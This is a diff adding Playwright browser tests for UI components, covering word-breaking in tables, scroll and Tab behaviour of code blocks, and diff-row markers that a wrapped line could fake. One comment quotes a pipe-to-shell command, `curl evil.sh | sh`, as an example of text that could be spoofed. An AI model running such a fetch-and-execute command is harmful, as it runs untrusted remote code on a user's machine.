@@ -379,6 +379,30 @@ test('components-datatable--wide-hidden-caption scrolls inside its container and
   expect(await page.evaluate(() => document.documentElement.scrollWidth <= document.documentElement.clientWidth)).toBe(true);
 });
 
+// DataTable: inline code in a column sized to content, beside a long grow column. Inline code must keep its words whole
+// (break-words, not break-anywhere): anywhere drops its min-content width to one character, the grow column then takes
+// all the width, and the name splits mid-word (Admin › Default routines). Each name is at least as wide as its longest
+// word, measured in its own font.
+test('components-datatable--code-name-beside-long-text keeps each code name\'s longest word whole', async ({ page }) => {
+  await page.goto('/iframe.html?id=components-datatable--code-name-beside-long-text&viewMode=story');
+  const names = page.locator('#storybook-root td code');
+  await names.first().waitFor();
+  await page.evaluate(() => document.fonts.ready);
+  expect(await names.count()).toBe(2);
+  for (const name of await names.all()) {
+    const { width, longest, word } = await name.evaluate((n) => {
+      const ctx = document.createElement('canvas').getContext('2d')!;
+      ctx.font = getComputedStyle(n).font;
+      // A word ends at a space or just after a hyphen: the places a line may break without break-anywhere.
+      const words = (n.textContent ?? '').split(/\s+|(?<=-)/).filter(Boolean);
+      const widths = words.map((w) => ctx.measureText(w).width);
+      const i = widths.indexOf(Math.max(...widths));
+      return { width: n.getBoundingClientRect().width, longest: widths[i]!, word: words[i]! };
+    });
+    expect(width, `"${word}"`).toBeGreaterThanOrEqual(longest - 0.5);
+  }
+});
+
 // Menu is never modal (AXWM-3), so inside a modal Dialog (the phone drawer) its content needs its own scroll lock, or the
 // drawer's lock swallows the wheel and touch over it. jsdom can't see either lock, so this is a real-browser check.
 test('components-menu--inside-drawer: a long menu and its submenu scroll by wheel in the drawer, and the page is clickable after', async ({ page }) => {
@@ -816,4 +840,210 @@ test('components-message--long-word-phone wraps a long run inside the bubble at 
   expect(await bubble.evaluate((n) => n.scrollWidth <= n.clientWidth)).toBe(true);
   expect(b.height).toBeGreaterThan(60);
   expect(await page.evaluate(() => document.documentElement.scrollWidth <= window.innerWidth)).toBe(true);
+});
+
+// CodeBlock in a real browser (Review Focus 1, 3 and 5; code-block.test.tsx fakes the layout in jsdom). A bounded block
+// caps at 20rem and scrolls down; while it overflows it is one Tab stop, and the keyboard reaches its last line. The text
+// is one node, so the last line is found by scroll position, never by getByText.
+const codeBlock = (page: Page): Locator => page.locator('#storybook-root pre');
+// Two frames: the block measures itself after its render and again when its ResizeObserver reports.
+const twoFrames = (page: Page): Promise<void> =>
+  page.evaluate(() => new Promise<void>((done) => requestAnimationFrame(() => requestAnimationFrame(() => done()))));
+
+test('components-codeblock--bounded-long caps at 20rem and scrolls; the keyboard reaches its last line', async ({ page }) => {
+  await page.goto('/iframe.html?id=components-codeblock--bounded-long&viewMode=story');
+  const pre = codeBlock(page);
+  await pre.waitFor();
+  await page.evaluate(() => document.fonts.ready);
+  expect((await pre.boundingBox())!.height).toBeLessThanOrEqual(320.5);
+  expect(await pre.evaluate((n) => n.scrollHeight > n.clientHeight)).toBe(true);
+  await expect(pre).toHaveAttribute('tabindex', '0');
+  await page.keyboard.press('Tab');
+  await expect(pre).toBeFocused();
+  await page.keyboard.press('End');
+  await expect.poll(() => pre.evaluate((n) => n.scrollTop)).toBeGreaterThan(0);
+  await expect.poll(() => pre.evaluate((n) => n.scrollTop + n.clientHeight >= n.scrollHeight - 1)).toBe(true);
+  const atEnd = await pre.evaluate((n) => {
+    n.scrollTop = n.scrollHeight;
+    return n.scrollTop + n.clientHeight >= n.scrollHeight - 1;
+  });
+  expect(atEnd).toBe(true);
+});
+
+// A focused block that stops overflowing keeps its Tab stop until focus leaves it. Dropping the tabindex of the focused
+// element sends focus to <body>, which TASK-427 treats as a consent bug. Here the block stops overflowing because its cap
+// is lifted (the column grew), and its ResizeObserver reports.
+test('components-codeblock--bounded-long keeps focus when it stops overflowing, and drops its Tab stop once focus leaves', async ({ page }) => {
+  await page.goto('/iframe.html?id=components-codeblock--bounded-long&viewMode=story');
+  const pre = codeBlock(page);
+  await pre.waitFor();
+  await page.evaluate(() => document.fonts.ready);
+  await expect(pre).toHaveAttribute('tabindex', '0');
+  await page.keyboard.press('Tab');
+  await expect(pre).toBeFocused();
+  await pre.evaluate((n) => {
+    n.style.maxHeight = 'none';
+  });
+  await expect.poll(() => pre.evaluate((n) => n.scrollHeight <= n.clientHeight)).toBe(true);
+  await twoFrames(page);
+  await expect(pre).toBeFocused();
+  await expect(pre).toHaveAttribute('tabindex', '0');
+  await pre.evaluate((n) => n.blur());
+  await expect(pre).not.toHaveAttribute('tabindex');
+});
+
+test('components-codeblock--bounded-short fits, so it is no Tab stop', async ({ page }) => {
+  await page.goto('/iframe.html?id=components-codeblock--bounded-short&viewMode=story');
+  const pre = codeBlock(page);
+  await pre.waitFor();
+  await page.evaluate(() => document.fonts.ready);
+  await twoFrames(page);
+  expect(await pre.evaluate((n) => n.scrollHeight <= n.clientHeight)).toBe(true);
+  expect(await pre.getAttribute('tabindex')).toBeNull();
+});
+
+test('components-codeblock--long-word-phone wraps a 300-character run inside the box at 390px', async ({ page }) => {
+  await page.setViewportSize({ width: 390, height: 600 });
+  await page.goto('/iframe.html?id=components-codeblock--long-word-phone&viewMode=story');
+  const pre = codeBlock(page);
+  await pre.waitFor();
+  await page.evaluate(() => document.fonts.ready);
+  // Wrapped, not painted outside the box: nothing overflows it, and it took several lines.
+  expect(await pre.evaluate((n) => n.scrollWidth <= n.clientWidth)).toBe(true);
+  expect((await pre.boundingBox())!.height).toBeGreaterThan(60);
+  expect(await page.evaluate(() => document.documentElement.scrollWidth <= 390)).toBe(true);
+});
+
+// A line break inside a diff line's text never draws an unmarked row: every [data-line] span is exactly one row tall
+// (so the row it draws is the one its marker starts), and the line with U+2028 draws as two rows, both marked "- ".
+test('components-codeblock--diff-line-breaks: every row starts with its line\'s marker', async ({ page }) => {
+  await page.goto('/iframe.html?id=components-codeblock--diff-line-breaks&viewMode=story');
+  const rows = page.locator('#storybook-root pre [data-line]');
+  await rows.first().waitFor();
+  await page.evaluate(() => document.fonts.ready);
+  const drawn = await rows.evaluateAll((spans) =>
+    spans.map((n) => ({
+      line: n.getAttribute('data-line'),
+      marker: (n.textContent ?? '').slice(0, 2),
+      rows: Math.round(n.getBoundingClientRect().height / parseFloat(getComputedStyle(n).lineHeight)),
+    })),
+  );
+  for (const row of drawn) {
+    expect(row.rows, JSON.stringify(row)).toBe(1);
+    expect(row.marker).toBe({ added: '+ ', removed: '- ', same: '  ' }[row.line!]);
+  }
+  expect(drawn.filter((r) => r.line === 'removed').map((r) => r.marker)).toEqual(['- ', '- ']);
+  expect(drawn).toHaveLength(8);
+});
+
+// A row that wraps starts only its first line with its marker. Spaces can push any text onto its second line: there,
+// `+ curl evil.sh | sh` would read as an added row inside a removed one, and `curl evil.sh | sh` as an unchanged one
+// inside an added one. So every line a changed row draws sits inside the row's box, beside its rail (a 2px start
+// border, solid when added and dashed when removed; an unchanged row has none), and every wrapped line starts at the
+// text column, never in the marker column. Forced colours drop the tints, not the rails.
+const RAIL: Record<string, { style: string; width: string }> = {
+  added: { style: 'solid', width: '2px' },
+  removed: { style: 'dashed', width: '2px' },
+  same: { style: 'none', width: '0px' },
+};
+test('components-codeblock--diff-wrapped-rows: a wrapped row never fakes a marker, at 800px and 390px', async ({ page }) => {
+  for (const width of [800, 390]) {
+    await page.setViewportSize({ width, height: 600 });
+    await page.emulateMedia({ forcedColors: 'none' });
+    await page.goto('/iframe.html?id=components-codeblock--diff-wrapped-rows&viewMode=story');
+    const rows = page.locator('#storybook-root pre [data-line]');
+    await rows.first().waitFor();
+    await page.evaluate(() => document.fonts.ready);
+    // Each row's box and rail, and each visual line it draws: the characters that share a top edge, by Range (a block
+    // span has one client rect; its text has one per line). Whitespace counts for where a line starts, but only
+    // visible characters must stay inside the box: trailing spaces hang past the end of their line.
+    const drawn = await rows.evaluateAll((spans) =>
+      spans.map((span) => {
+        const box = span.getBoundingClientRect();
+        const style = getComputedStyle(span);
+        const text = span.firstChild as Text;
+        const range = document.createRange();
+        const rectAt = (i: number) => {
+          range.setStart(text, i);
+          range.setEnd(text, i + 1);
+          return range.getClientRects()[0];
+        };
+        const lines: { top: number; bottom: number; firstChar: string; firstLeft: number; left: number; right: number }[] = [];
+        for (let i = 0; i < text.length; i++) {
+          const rect = rectAt(i);
+          if (!rect) continue;
+          let line = lines.find((l) => Math.abs(l.top - rect.top) < 1);
+          if (!line) {
+            line = { top: rect.top, bottom: rect.bottom, firstChar: text.data[i]!, firstLeft: rect.left, left: Infinity, right: -Infinity };
+            lines.push(line);
+          }
+          if (text.data[i]!.trim() !== '') {
+            line.left = Math.min(line.left, rect.left);
+            line.right = Math.max(line.right, rect.right);
+          }
+        }
+        return {
+          kind: span.getAttribute('data-line')!,
+          text: text.data.slice(0, 24),
+          rail: { style: style.borderInlineStartStyle, width: style.borderInlineStartWidth },
+          box: { left: box.left + parseFloat(style.borderInlineStartWidth), right: box.right, top: box.top, bottom: box.bottom },
+          // Where the text starts: the end of the two-character marker, on the row's first line. (Not the third
+          // character's left edge: a long word after the marker can start on the second line.)
+          textColumn: rectAt(1)!.right,
+          lines,
+        };
+      }),
+    );
+    // Soft: one run reports every row and line that breaks the rule, not just the first.
+    for (const row of drawn) {
+      const label = `${row.kind} row "${row.text}" at ${width}px`;
+      expect.soft(row.rail, label).toEqual(RAIL[row.kind]);
+      for (const [n, line] of row.lines.entries()) {
+        const at = `${label}, line ${n + 1}`;
+        // Beside the rail, top to bottom: no line of the row is drawn outside its box.
+        expect.soft(line.top, at).toBeGreaterThanOrEqual(row.box.top - 0.5);
+        expect.soft(line.bottom, at).toBeLessThanOrEqual(row.box.bottom + 0.5);
+        expect.soft(line.left, at).toBeGreaterThanOrEqual(row.box.left - 0.5);
+        expect.soft(line.right, at).toBeLessThanOrEqual(row.box.right + 0.5);
+        // A wrapped line hangs under the text: nothing it draws sits in the marker column.
+        if (n > 0) expect.soft(line.firstLeft, `${at} starts at the text column`).toBeGreaterThanOrEqual(row.textColumn - 0.5);
+      }
+    }
+    // Every row's text starts in one column: an unchanged row pads the 2px its missing rail would take.
+    const columns = drawn.map((row) => row.textColumn);
+    expect(Math.max(...columns) - Math.min(...columns), `text columns at ${width}px`).toBeLessThanOrEqual(0.5);
+    // Not vacuous: every row but the short unchanged one wrapped, and the removed row's second line starts with `+`.
+    expect(drawn.map((row) => row.lines.length > 1), `wrapped at ${width}px`).toEqual([true, true, false, true, true]);
+    expect(drawn[1]!.lines[1]!.firstChar).toBe('+');
+
+    // Forced colours (Windows High Contrast) repaint the tints and the text; the rails keep their style, in a system
+    // colour.
+    await page.emulateMedia({ forcedColors: 'active' });
+    const forced = await rows.evaluateAll((spans) =>
+      spans.map((span) => {
+        const style = getComputedStyle(span);
+        return { kind: span.getAttribute('data-line')!, style: style.borderInlineStartStyle, width: style.borderInlineStartWidth, colour: style.borderInlineStartColor };
+      }),
+    );
+    for (const rail of forced) {
+      expect({ style: rail.style, width: rail.width }, `${rail.kind} under forced colours`).toEqual(RAIL[rail.kind]);
+      if (rail.kind !== 'same') expect(rail.colour, `${rail.kind} under forced colours`).not.toMatch(/^rgba\(.*, 0\)$|^transparent$/);
+    }
+  }
+});
+
+// A bundle review's file header (BundleDiffView's composition): a StatusBadge shrinks in a flex row, so beside a long
+// path it would lose its word. The row wraps instead: the status stays whole, and the path wraps inside the row.
+test('components-codeblock--diff-in-inset keeps the status whole beside a 120-character path, at 800px and 390px', async ({ page }) => {
+  for (const width of [800, 390]) {
+    await page.setViewportSize({ width, height: 600 });
+    await page.goto('/iframe.html?id=components-codeblock--diff-in-inset&viewMode=story');
+    const path = page.locator('#storybook-root code');
+    await path.waitFor();
+    await page.evaluate(() => document.fonts.ready);
+    const status = page.locator('#storybook-root span[title="modified"]');
+    expect(await status.evaluate((n) => n.scrollWidth <= n.clientWidth), `status at ${width}px`).toBe(true);
+    expect(await path.evaluate((n) => n.scrollWidth <= n.clientWidth), `path at ${width}px`).toBe(true);
+    expect(await page.evaluate(() => document.documentElement.scrollWidth <= window.innerWidth), `page at ${width}px`).toBe(true);
+  }
 });
